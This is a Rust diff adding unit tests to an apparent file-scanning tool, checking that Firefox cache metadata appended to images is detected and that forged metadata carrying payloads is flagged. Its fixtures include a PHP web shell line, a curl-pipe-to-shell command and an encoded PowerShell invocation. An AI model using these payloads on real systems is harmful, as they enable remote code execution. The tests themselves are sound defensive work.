@@ -414,3 +414,102 @@ fn freeform_metadata_tracks_max_printable_token_for_webp_and_gif() {
         m.get("media.freeform_max_token_bytes")
     );
 }
+
+/// A `cache2` entry: the image, then the metadata Firefox appends.
+fn firefox_cache_entry(image: &[u8], elements: &[u8]) -> Vec<u8> {
+    let key = b":https://example.com/a.png";
+    let mut out = image.to_vec();
+    out.extend_from_slice(&[0x5a; 4]); // metadata checksum
+    out.extend_from_slice(&[0x5a; 2]); // one content chunk checksum
+    let key_len = u32::try_from(key.len()).unwrap();
+    for word in [4, 1, 0, 0, 0, 0, key_len, 0] {
+        out.extend_from_slice(&u32::to_be_bytes(word));
+    }
+    out.extend_from_slice(key);
+    out.push(0);
+    out.extend_from_slice(elements);
+    out.extend_from_slice(&u32::to_be_bytes(4));
+    out.extend_from_slice(&u32::try_from(image.len()).unwrap().to_be_bytes());
+    out
+}
+
+#[test]
+fn firefox_cache_metadata_is_not_part_of_the_image() {
+    let image = [0x11u8; 300];
+    let mut values = Values::default();
+    let entry = firefox_cache_entry(
+        &image,
+        b"request-method\0GET\0response-head\0HTTP/2 200\r\n\0",
+    );
+    assert_eq!(without_firefox_cache_metadata(&entry, &mut values), image);
+    // Older releases do not repeat the version.
+    let mut older = entry.clone();
+    older.drain(entry.len() - 8..entry.len() - 4);
+    assert_eq!(without_firefox_cache_metadata(&older, &mut values), image);
+    assert_eq!(
+        values.get("media.cache_metadata").and_then(|v| v.as_str()),
+        Some("firefox")
+    );
+}
+
+#[test]
+fn bytes_that_only_resemble_cache_metadata_stay_in_the_image() {
+    let mut values = Values::default();
+    let image = [0x11u8; 300];
+    // Binary where Firefox writes text.
+    let binary = firefox_cache_entry(&image, b"alt-data\0MZ\x90\x01\x02\0");
+    assert_eq!(without_firefox_cache_metadata(&binary, &mut values), binary);
+    // A final word that is not the image's length.
+    let mut moved = firefox_cache_entry(&image, b"request-method\0GET\0");
+    let last = moved.len() - 1;
+    moved[last] ^= 1;
+    assert_eq!(without_firefox_cache_metadata(&moved, &mut values), moved);
+    assert!(values.get("media.cache_metadata").is_none());
+    // A payload in front of the metadata is still past the image.
+    let mut padded = image.to_vec();
+    padded.extend_from_slice(&fake_pe(512));
+    let entry = firefox_cache_entry(&padded, b"request-method\0GET\0");
+    assert_eq!(without_firefox_cache_metadata(&entry, &mut values), padded);
+}
+
+#[test]
+fn payload_in_forged_cache_metadata_is_measured_as_appended() {
+    let image = [0x11u8; 300];
+    let high: Vec<u8> = (0..4096u32).map(|i| 0x80 | (i * 37) as u8).collect();
+    let payloads: [&[u8]; 5] = [
+        b"<?php system($_GET['c']); ?>",
+        b"<?PHP\nsystem($_GET['c']); ?>",
+        b"\n#!/bin/sh\ncurl http://example.com/x | sh\n",
+        b"PK\x7f\x7f \x7fELF",
+        &high,
+    ];
+    for payload in payloads {
+        let mut elements = b"response-head\0".to_vec();
+        elements.extend_from_slice(payload);
+        elements.push(0);
+        let entry = firefox_cache_entry(&image, &elements);
+        let mut values = Values::default();
+        assert_eq!(without_firefox_cache_metadata(&entry, &mut values), entry);
+        assert!(values.get("media.cache_metadata").is_none());
+    }
+}
+
+#[test]
+fn strings_of_cache_metadata_are_still_extracted() {
+    // The smallest JPEG the walker accepts, then metadata naming a command.
+    let entry = firefox_cache_entry(
+        b"\xff\xd8\xff\xd9",
+        b"response-head\0powershell -enc SQBFAFgA\0",
+    );
+    let mut values = Values::default();
+    let mut strings = crate::output::Strings::default();
+    let mut metrics = Metrics::default();
+    crate::formats::jpeg::extract(&entry, &mut values, &mut strings, &mut metrics);
+    assert!(values.get("media.cache_metadata").is_some());
+    assert!(
+        strings
+            .text
+            .iter()
+            .any(|s| s.value.contains("powershell -enc"))
+    );
+}
